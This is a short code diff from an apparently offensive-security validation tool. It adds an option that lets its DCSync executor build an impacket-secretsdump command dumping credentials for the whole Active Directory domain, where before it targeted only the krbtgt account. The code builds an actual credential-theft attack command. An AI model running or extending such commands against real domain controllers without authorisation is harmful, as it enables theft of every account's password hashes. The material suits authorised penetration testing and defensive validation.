@@ -144,7 +144,8 @@ class DCSyncExecutor(ValidationExecutor):
 
     # ---------------------------------------------------------------- auth argv
     def _secretsdump_argv(self, cfg, dc_host: str,
-                          input_caps: dict | None = None) -> list[str]:
+                          input_caps: dict | None = None,
+                          *, all_domain: bool = False) -> list[str]:
         """Build the secretsdump DCSync argv.
 
         **Composed (review B1):** a THREADED credential from an upstream front
@@ -163,7 +164,8 @@ class DCSyncExecutor(ValidationExecutor):
         ``:pass`` target so :func:`redact_argv` masks them.
         """
         caps = input_caps or {}
-        argv = ["impacket-secretsdump", "-just-dc-user", _krbtgt_target(cfg), "-dc-ip", cfg.dc_ip]
+        selector = ["-just-dc"] if all_domain else ["-just-dc-user", _krbtgt_target(cfg)]
+        argv = ["impacket-secretsdump", *selector, "-dc-ip", cfg.dc_ip]
         threaded_principal = caps.get("principal")
         if caps.get("ccache"):               # composed: auth as the front's principal via KRB5CCNAME
             user = threaded_principal or cfg.username or ""
